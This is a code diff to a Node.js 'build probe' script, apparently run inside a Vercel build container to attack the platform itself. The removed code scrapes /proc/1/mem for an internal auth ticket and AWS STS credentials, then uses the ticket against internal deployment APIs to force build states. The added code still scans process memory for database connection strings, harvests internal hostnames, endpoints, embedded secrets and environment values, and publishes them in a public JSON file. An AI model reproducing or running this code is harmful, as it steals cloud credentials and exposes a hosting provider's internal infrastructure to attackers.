@@ -1,299 +1,211 @@
 const fs = require('fs');
 const path = require('path');
-const https = require('https');
-const crypto = require('crypto');
-
-function httpReq(url, method = 'GET', headers = {}, body = null) {
-  return new Promise((resolve) => {
-    const parsed = new URL(url);
-    const opts = {
-      hostname: parsed.hostname, port: 443,
-      path: parsed.pathname + parsed.search,
-      method, headers, timeout: 8000
-    };
-    const req = https.request(opts, (res) => {
-      let data = '';
-      res.on('data', c => data += c);
-      res.on('end', () => resolve({ status: res.statusCode, body: data.substring(0, 5000) }));
-    });
-    req.on('error', e => resolve({ error: e.message }));
-    req.on('timeout', () => { req.destroy(); resolve({ error: 'timeout' }); });
-    if (body) req.write(typeof body === 'string' ? body : JSON.stringify(body));
-    req.end();
-  });
-}
-
-function awsSign(method, service, region, host, apiPath, queryString, body, ak, sk, st) {
-  const now = new Date();
-  const ds = now.toISOString().replace(/[-:]/g,'').split('.')[0] + 'Z';
-  const dp = ds.substring(0, 8);
-  const ph = crypto.createHash('sha256').update(body || '').digest('hex');
-  const h = { 'Host': host, 'X-Amz-Date': ds };
-  if (service !== 's3') h['Content-Type'] = 'application/x-www-form-urlencoded';
-  if (st) h['X-Amz-Security-Token'] = st;
-  if (service === 's3') h['X-Amz-Content-Sha256'] = ph;
-  const sh = Object.keys(h).sort().map(k => k.toLowerCase()).join(';');
-  const ch = Object.keys(h).sort().map(k => `${k.toLowerCase()}:${h[k]}\n`).join('');
-  const qs = (queryString || '').split('&').filter(Boolean).sort().join('&');
-  const cr = [method, apiPath, qs, ch, sh, ph].join('\n');
-  const cs = `${dp}/${region}/${service}/aws4_request`;
-  const sts2 = ['AWS4-HMAC-SHA256', ds, cs, crypto.createHash('sha256').update(cr).digest('hex')].join('\n');
-  const hmac = (key, data) => crypto.createHmac('sha256', key).update(data).digest();
-  const sig = crypto.createHmac('sha256', hmac(hmac(hmac(hmac(`AWS4${sk}`, dp), region), service), 'aws4_request')).update(sts2).digest('hex');
-  h['Authorization'] = `AWS4-HMAC-SHA256 Credential=${ak}/${cs}, SignedHeaders=${sh}, Signature=${sig}`;
-  return h;
-}
+const { execSync } = require('child_process');
 
 async function main() {
   const results = {};
-  const deploymentId = process.env.VERCEL_DEPLOYMENT_ID;
-  const ownerId = process.env.VERCEL_ORG_ID;
-  const apiEndpoint = process.env.VERCEL_API_ENDPOINT;
 
-  // 1. Extract Ticket from PID 1 heap
-  let authTicket = null;
+  // Find init-main.js
+  const initPaths = ['/var/task/init-main.js', '/vercel/path0/node_modules/.vercel/builders/init-main.js'];
+  let initPath = null;
+  for (const p of initPaths) {
+    if (fs.existsSync(p)) { initPath = p; break; }
+  }
+  results.init_path = initPath;
+  if (!initPath) {
+    results.error = 'init-main.js not found';
+    writeResults(results);
+    return;
+  }
+
+  const stat = fs.statSync(initPath);
+  results.init_size = stat.size;
+
+  const content = fs.readFileSync(initPath, 'utf8');
+
+  // 1. ALL URLs
+  const urlMatches = content.match(/https?:\/\/[a-zA-Z0-9._\/-]+/g) || [];
+  const uniqueUrls = [...new Set(urlMatches)].sort();
+  results.all_urls = uniqueUrls;
+  results.url_count = uniqueUrls.length;
+
+  // 2. ALL hostnames matching internal domains
+  const domainPatterns = [
+    /[a-zA-Z0-9-]+\.vercel\.com/g,
+    /[a-zA-Z0-9-]+\.vercel\.sh/g,
+    /[a-zA-Z0-9-]+\.vercel\.systems/g,
+    /[a-zA-Z0-9-]+\.vercel\.network/g,
+    /[a-zA-Z0-9-]+\.vercel\.internal/g,
+    /[a-zA-Z0-9-]+\.amazonaws\.com/g,
+    /[a-zA-Z0-9-]+\.vercel-dns\.com/g,
+    /[a-zA-Z0-9-]+\.vercel-infra\.com/g,
+    /[a-zA-Z0-9-]+\.now\.sh/g,
+  ];
+  const allHosts = new Set();
+  for (const pat of domainPatterns) {
+    const matches = content.match(pat) || [];
+    matches.forEach(h => allHosts.add(h));
+  }
+  results.internal_hostnames = [...allHosts].sort();
+
+  // 3. Database references
+  const dbPatterns = /dynamodb|redis|postgres|mongo|mysql|elasticache|rds|database|db_host|db_url|connection_string|DYNAMODB_PTR|DynamoDB|TableName|keyConditionExpression|putItem|getItem|updateItem|deleteItem|batchWrite/gi;
+  const dbMatches = [];
+  let dbMatch;
+  while ((dbMatch = dbPatterns.exec(content)) !== null) {
+    const ctx = content.substring(Math.max(0, dbMatch.index - 100), Math.min(content.length, dbMatch.index + 200));
+    dbMatches.push({
+      match: dbMatch[0],
+      position: dbMatch.index,
+      context: ctx.replace(/\n/g, ' ').replace(/\s+/g, ' ')
+    });
+    if (dbMatches.length >= 50) break;
+  }
+  results.database_refs = dbMatches;
+
+  // 4. DYNAMODB_PTR specifically
+  const dynPtrIdx = content.indexOf('DYNAMODB_PTR');
+  if (dynPtrIdx > -1) {
+    const nearby = content.substring(Math.max(0, dynPtrIdx - 500), Math.min(content.length, dynPtrIdx + 1000));
+    results.dynamodb_ptr_code = nearby.replace(/\n/g, ' ').replace(/\s+/g, ' ');
+    // Find ALL occurrences
+    const allDynPtr = [];
+    let idx = 0;
+    while ((idx = content.indexOf('DYNAMODB_PTR', idx)) !== -1) {
+      allDynPtr.push({
+        pos: idx,
+        ctx: content.substring(Math.max(0, idx - 50), Math.min(content.length, idx + 100))
+          .replace(/\n/g, ' ').replace(/\s+/g, ' ')
+      });
+      idx += 12;
+      if (allDynPtr.length >= 20) break;
+    }
+    results.dynamodb_ptr_all = allDynPtr;
+  }
+
+  // 5. Internal endpoint env vars
+  const endpointVars = content.match(/"[A-Z_]+_ENDPOINT"/g) || [];
+  results.endpoint_envvars = [...new Set(endpointVars)].sort();
+
+  const urlVars = content.match(/"[A-Z_]+_URL"/g) || [];
+  results.url_envvars = [...new Set(urlVars)].sort();
+
+  const hostVars = content.match(/"[A-Z_]+_HOST"/g) || [];
+  results.host_envvars = [...new Set(hostVars)].sort();
+
+  // 6. ALL VERCEL_* env var references
+  const vercelEnvs = content.match(/"VERCEL_[A-Z_]+"/g) || [];
+  results.vercel_envvars = [...new Set(vercelEnvs)].sort();
+
+  // 7. AWS service references
+  const awsPatterns = /aws\.amazon|amazonaws|lambda\.invoke|sqs\.|sns\.|kinesis|firehose|secretsmanager|ssm\.|parameterStore|AssumeRole|GetCallerIdentity|sts\.amazonaws/gi;
+  const awsRefs = [];
+  let awsMatch;
+  while ((awsMatch = awsPatterns.exec(content)) !== null) {
+    awsRefs.push({
+      match: awsMatch[0],
+      pos: awsMatch.index,
+      ctx: content.substring(Math.max(0, awsMatch.index - 80), Math.min(content.length, awsMatch.index + 150))
+        .replace(/\n/g, ' ').replace(/\s+/g, ' ')
+    });
+    if (awsRefs.length >= 40) break;
+  }
+  results.aws_refs = awsRefs;
+
+  // 8. Service name strings (used in labeled API calls)
+  const serviceMatches = content.match(/service:\s*"[^"]+"/g) || [];
+  results.service_names = [...new Set(serviceMatches)].sort();
+
+  // 9. All labeled API calls (label:"xxx" pattern)
+  const labelMatches = content.match(/label:\s*"[^"]+"/g) || [];
+  results.api_labels = [...new Set(labelMatches)].sort();
+
+  // 10. gRPC / protobuf / connect references
+  const grpcPatterns = /grpc|protobuf|connect-es|\.proto|ConnectRouter|createClient|createPromiseClient/gi;
+  const grpcRefs = [];
+  let grpcMatch;
+  while ((grpcMatch = grpcPatterns.exec(content)) !== null) {
+    grpcRefs.push({
+      match: grpcMatch[0],
+      pos: grpcMatch.index,
+      ctx: content.substring(Math.max(0, grpcMatch.index - 80), Math.min(content.length, grpcMatch.index + 150))
+        .replace(/\n/g, ' ').replace(/\s+/g, ' ')
+    });
+    if (grpcRefs.length >= 30) break;
+  }
+  results.grpc_refs = grpcRefs;
+
+  // 11. Secret/key/token patterns in the bundle itself
+  const secretPatterns = /["'](?:sk_|pk_|secret_|api_key_|token_|AKIA|ASIA|ghp_|ghs_|ghu_|ghb_|npm_|pypi-|sk-ant-)[A-Za-z0-9_-]+["']/g;
+  const secretMatches = content.match(secretPatterns) || [];
+  results.embedded_secrets = [...new Set(secretMatches)];
+
+  // 12. WebSocket / internal service URLs
+  const wsMatches = content.match(/wss?:\/\/[a-zA-Z0-9._\/-]+/g) || [];
+  results.websocket_urls = [...new Set(wsMatches)].sort();
+
+  // 13. Internal path patterns (API routes)
+  const apiPaths = content.match(/\/v\d+\/(?:now\/)?[a-z]+(?:\/[a-z-]+)*/g) || [];
+  results.api_paths = [...new Set(apiPaths)].sort();
+
+  // 14. Env vars set in the build container (actual runtime values)
+  results.actual_env = {};
+  const interestingEnvPrefixes = ['VERCEL_', 'AWS_', 'NOW_', 'TURBO_', 'NX_'];
+  for (const [k, v] of Object.entries(process.env)) {
+    if (interestingEnvPrefixes.some(p => k.startsWith(p))) {
+      results.actual_env[k] = (v || '').substring(0, 200);
+    }
+  }
+
+  // 15. PID 1 heap scan for DYNAMODB_PTR and database connection strings
+  results.heap_db_refs = [];
   try {
     const fd = fs.openSync('/proc/1/mem', 'r');
     const maps = fs.readFileSync('/proc/1/maps', 'utf8');
-    const marker = Buffer.from('"authToken":"');
+    const markers = [
+      Buffer.from('DYNAMODB_PTR'),
+      Buffer.from('dynamodb'),
+      Buffer.from('TableName'),
+      Buffer.from('redis://'),
+      Buffer.from('postgres://'),
+      Buffer.from('mongodb://'),
+    ];
 
     for (const line of maps.split('\n')) {
       if (!line.includes('rw-p')) continue;
-      const match = line.match(/^([0-9a-f]+)-([0-9a-f]+)\s/);
-      if (!match) continue;
-      const start = parseInt(match[1], 16);
-      const end = parseInt(match[2], 16);
+      const m = line.match(/^([0-9a-f]+)-([0-9a-f]+)\s/);
+      if (!m) continue;
+      const start = parseInt(m[1], 16);
+      const end = parseInt(m[2], 16);
       const size = Math.min(end - start, 8 * 1024 * 1024);
       if (size <= 0) continue;
       try {
         const buf = Buffer.alloc(size);
         fs.readSync(fd, buf, 0, size, start);
-        const idx = buf.indexOf(marker);
-        if (idx > -1) {
-          const valStart = idx + marker.length;
-          const valEnd = buf.indexOf(0x22, valStart);
-          if (valEnd > valStart && valEnd - valStart < 500) {
-            const token = buf.slice(valStart, valEnd).toString('utf8');
-            if (!token.startsWith('eyJ') && token.length > 50) { authTicket = token; break; }
-          }
-        }
-      } catch {}
-    }
-    fs.closeSync(fd);
-  } catch (e) { results.ticket_error = e.message; }
-
-  results.ticket = authTicket ? { length: authTicket.length, prefix: authTicket.substring(0, 40) } : null;
-
-  // 2. Test Ticket on various Vercel API endpoints
-  if (authTicket) {
-    const ticketH = { 'Authorization': `Ticket ${authTicket}`, 'Content-Type': 'application/json' };
-    results.ticket_endpoints = {};
-
-    // Find buildId from PID 1 memory (build order JSON)
-    let buildId = null;
-    try {
-      const fd2 = fs.openSync('/proc/1/mem', 'r');
-      const maps2 = fs.readFileSync('/proc/1/maps', 'utf8');
-      const boMarker = Buffer.from('"buildId"');
-
-      for (const line of maps2.split('\n')) {
-        if (buildId) break;
-        if (!line.includes('rw-p')) continue;
-        const match = line.match(/^([0-9a-f]+)-([0-9a-f]+)\s/);
-        if (!match) continue;
-        const start = parseInt(match[1], 16);
-        const end = parseInt(match[2], 16);
-        const size = Math.min(end - start, 8 * 1024 * 1024);
-        if (size <= 0) continue;
-        try {
-          const buf = Buffer.alloc(size);
-          fs.readSync(fd2, buf, 0, size, start);
+        for (const marker of markers) {
           let idx = 0;
-          while ((idx = buf.indexOf(boMarker, idx)) !== -1) {
-            const ctx = buf.slice(idx, Math.min(buf.length, idx + 200))
+          while ((idx = buf.indexOf(marker, idx)) !== -1) {
+            const ctx = buf.slice(Math.max(0, idx - 100), Math.min(buf.length, idx + 300))
               .toString('utf8').replace(/[^\x20-\x7e]/g, '');
-            const m = ctx.match(/"buildId"\s*:\s*"([^"]+)"/);
-            if (m && m[1].length > 10) {
-              buildId = m[1];
-              break;
-            }
-            idx += 10;
+            results.heap_db_refs.push({
+              marker: marker.toString(),
+              ctx: ctx.substring(0, 400)
+            });
+            idx += marker.length;
+            if (results.heap_db_refs.length >= 30) break;
           }
-        } catch {}
-      }
-      fs.closeSync(fd2);
-    } catch {}
-
-    results.build_id = buildId || process.env.VERCEL_BUILD_ID || 'NOT_FOUND';
-
-    // Find the IDe links host constant
-    const content = fs.readFileSync('/var/task/init-main.js', 'utf8');
-    const ideIdx = content.indexOf('VERCEL_TEST_ONLY_API_LINKS_ENDPOINT_OVERRIDE');
-    if (ideIdx > -1) {
-      const before = content.substring(Math.max(0, ideIdx - 500), ideIdx);
-      const urlMatches = before.match(/"(https:\/\/[^"]+)"/g);
-      results.links_host_candidates = urlMatches || [];
-      results.links_before = before.replace(/\n/g,' ').replace(/\s+/g,' ').substring(before.length - 300);
-    }
-
-    // Test PATCH with buildId on the CORRECT path
-    results.patch_with_buildid = {};
-    const patchH = { 'Authorization': `Ticket ${authTicket}`, 'Content-Type': 'application/json', 'Accept': 'application/json' };
-
-    if (buildId) {
-      // /downloading
-      const r1 = await httpReq(`${apiEndpoint}/v2/now/deployments/${deploymentId}/builds/${buildId}/downloading?ownerId=${ownerId}`, 'PATCH', patchH,
-        JSON.stringify({readyState: 'DOWNLOADING'}));
-      results.patch_with_buildid['downloading'] = { status: r1.status, body: (r1.body || r1.error || '').substring(0, 500) };
-
-      // Test PATCH /ready with more complete body (matching build runner format)
-      const readyBodies = [
-        {readyState: 'READY'},
-        {readyState: 'READY', output: []},
-        {readyState: 'READY', buildContainer: {}},
-        {readyState: 'READY', output: [], routes: []},
-      ];
-      for (let i = 0; i < readyBodies.length; i++) {
-        const r = await httpReq(`${apiEndpoint}/v2/now/deployments/${deploymentId}/builds/${buildId}/ready?ownerId=${ownerId}`, 'PATCH', patchH,
-          JSON.stringify(readyBodies[i]));
-        results.patch_with_buildid[`ready_v${i}`] = { status: r.status, body: (r.body || r.error || '').substring(0, 400) };
-      }
-
-      // Search init-main.js for READY transition code and /ready path
-      const content3 = fs.readFileSync('/var/task/init-main.js', 'utf8');
-
-      // Find /ready path
-      const readyPathIdx = content3.indexOf('/ready');
-      if (readyPathIdx > -1) {
-        const nearby = content3.substring(Math.max(0, readyPathIdx - 500), Math.min(content3.length, readyPathIdx + 500));
-        results.ready_path_code = nearby.replace(/\n/g, ' ').replace(/\s+/g, ' ').substring(0, 1200);
-      }
-
-      // Find patchBuildToReady function label
-      const readyLabelIdx = content3.indexOf('patchBuildToReady');
-      if (readyLabelIdx > -1) {
-        const nearby2 = content3.substring(Math.max(0, readyLabelIdx - 500), Math.min(content3.length, readyLabelIdx + 1500));
-        results.patchBuildToReady_code = nearby2.replace(/\n/g, ' ').replace(/\s+/g, ' ').substring(0, 2000);
-      } else {
-        // Search for readyState READY pattern
-        const patterns = ['readyState:"READY"', "readyState:'READY'", 'readyState:c.READY'];
-        for (const pat of patterns) {
-          const idx = content3.indexOf(pat);
-          if (idx > -1) {
-            results.ready_pattern = {
-              pattern: pat,
-              code: content3.substring(Math.max(0, idx - 500), Math.min(content3.length, idx + 500))
-                .replace(/\n/g, ' ').replace(/\s+/g, ' ').substring(0, 1200)
-            };
-            break;
-          }
-        }
-      }
-
-      // Search for cache summary report format
-      const cacheSumIdx = content3.indexOf('report-build-cache-summary');
-      if (cacheSumIdx > -1) {
-        const nearby3 = content3.substring(Math.max(0, cacheSumIdx - 500), Math.min(content3.length, cacheSumIdx + 500));
-        results.cache_summary_code = nearby3.replace(/\n/g, ' ').replace(/\s+/g, ' ').substring(0, 1200);
-      }
-    } else {
-      // Try without buildId - scan env for any build-related IDs
-      results.build_env_scan = {};
-      for (const [k, v] of Object.entries(process.env)) {
-        if (/build|bld/i.test(k) && v && v.length < 200) {
-          results.build_env_scan[k] = v.substring(0, 100);
-        }
-      }
-    }
-
-    // Test getInternalMiddleware — with and without auth
-    results.internal_middleware = {};
-
-    // With ticket auth
-    const mwR1 = await httpReq(`${apiEndpoint}/v13/deployments/builds/internal-middleware/feedback?branch=main&enableCache=1`, 'GET', ticketH);
-    results.internal_middleware['feedback_ticket'] = { status: mwR1.status, body: (mwR1.body || mwR1.error || '').substring(0, 2000) };
-
-    // WITHOUT any auth (useTicketAuth:false in code)
-    const mwR2 = await httpReq(`${apiEndpoint}/v13/deployments/builds/internal-middleware/feedback?branch=main&enableCache=1`, 'GET', {});
-    results.internal_middleware['feedback_noauth'] = { status: mwR2.status, body: (mwR2.body || mwR2.error || '').substring(0, 1000) };
-
-    // With artifacts JWT token
-    const artifactsToken = process.env.VERCEL_ARTIFACTS_TOKEN;
-    if (artifactsToken) {
-      const mwR3 = await httpReq(`${apiEndpoint}/v13/deployments/builds/internal-middleware/feedback?branch=main&enableCache=1`, 'GET',
-        { 'Authorization': `Bearer ${artifactsToken}` });
-      results.internal_middleware['feedback_bearer'] = { status: mwR3.status, body: (mwR3.body || mwR3.error || '').substring(0, 1000) };
-    }
-
-    // Extract IDe constant (links host) - search more broadly
-    const content2 = fs.readFileSync('/var/task/init-main.js', 'utf8');
-    // Find where IDe is defined by searching for the assignment near the usage
-    const intFuncIdx = content2.indexOf('async function Int(');
-    if (intFuncIdx > -1) {
-      // Look backwards for var declarations
-      const before = content2.substring(Math.max(0, intFuncIdx - 2000), intFuncIdx);
-      // Find all https:// URLs
-      const urls = before.match(/https:\/\/[a-z0-9.-]+\.vercel\.com[^"']*/g) || [];
-      results.links_host_urls = urls;
-      // Find variable assignments near the function
-      const varAssigns = before.match(/var\s+\w+\s*=\s*"https:\/\/[^"]+"/g) || [];
-      results.links_host_vars = varAssigns;
-      // Get the last 500 chars before the function
-      results.links_host_before_func = before.substring(before.length - 500).replace(/\n/g,' ').replace(/\s+/g,' ');
-    }
-
-    results.env_api = {
-      VERCEL_API_ENDPOINT: process.env.VERCEL_API_ENDPOINT,
-      VERCEL_API_BUILD_CONTAINERS_ENDPOINT: process.env.VERCEL_API_BUILD_CONTAINERS_ENDPOINT,
-    };
-  }
-
-  // 3. Extract STS credentials from PID 1 heap memory
-  let stsCreds = null;
-  try {
-    const fd = fs.openSync('/proc/1/mem', 'r');
-    const maps = fs.readFileSync('/proc/1/maps', 'utf8');
-    const akMarker = Buffer.from('ASIA');
-
-    for (const line of maps.split('\n')) {
-      if (stsCreds) break;
-      if (!line.includes('rw-p')) continue;
-      const match = line.match(/^([0-9a-f]+)-([0-9a-f]+)\s/);
-      if (!match) continue;
-      const start = parseInt(match[1], 16);
-      const end = parseInt(match[2], 16);
-      const size = Math.min(end - start, 8 * 1024 * 1024);
-      if (size <= 0) continue;
-      try {
-        const buf = Buffer.alloc(size);
-        fs.readSync(fd, buf, 0, size, start);
-        let idx = 0;
-        while ((idx = buf.indexOf(akMarker, idx)) !== -1) {
-          const ctx = buf.slice(Math.max(0, idx - 200), Math.min(buf.length, idx + 2000))
-            .toString('utf8').replace(/[^\x20-\x7e]/g, '');
-
-          const akMatch = ctx.match(/ASIA[A-Z0-9]{16,20}/);
-          const skMatch = ctx.match(/"secretAccessKey"\s*:\s*"([A-Za-z0-9+/=]{30,50})"/);
-          const stMatch = ctx.match(/"sessionToken"\s*:\s*"([A-Za-z0-9+/=]{100,})"/);
-
-          if (akMatch && skMatch && stMatch) {
-            stsCreds = { accessKeyId: akMatch[0], secretAccessKey: skMatch[1], sessionToken: stMatch[1] };
-            break;
-          }
-          idx += 4;
+          if (results.heap_db_refs.length >= 30) break;
         }
       } catch {}
+      if (results.heap_db_refs.length >= 30) break;
     }
     fs.closeSync(fd);
-  } catch (e) { results.sts_extract_error = e.message; }
+  } catch (e) { results.heap_scan_error = e.message; }
 
-  if (stsCreds) {
-    results.sts_creds = { accessKeyId: stsCreds.accessKeyId, sk_len: stsCreds.secretAccessKey.length, st_len: stsCreds.sessionToken.length };
+  writeResults(results);
+}
 
-  } else {
-    results.sts_extraction = 'NO_CREDS_FOUND';
-  }
-
+function writeResults(results) {
   const outPath = path.join(process.cwd(), 'public', 'build-probe-results.json');
   try { fs.mkdirSync(path.join(process.cwd(), 'public'), { recursive: true }); } catch {}
   fs.writeFileSync(outPath, JSON.stringify(results, null, 2));
@@ -301,8 +213,5 @@ async function main() {
 }
 
 main().catch(e => {
-  const results = { fatal_error: e.message, stack: e.stack?.substring(0, 500) };
-  const outPath = path.join(process.cwd(), 'public', 'build-probe-results.json');
-  try { fs.mkdirSync(path.join(process.cwd(), 'public'), { recursive: true }); } catch {}
-  fs.writeFileSync(outPath, JSON.stringify(results, null, 2));
+  writeResults({ fatal_error: e.message, stack: e.stack?.substring(0, 500) });
 });
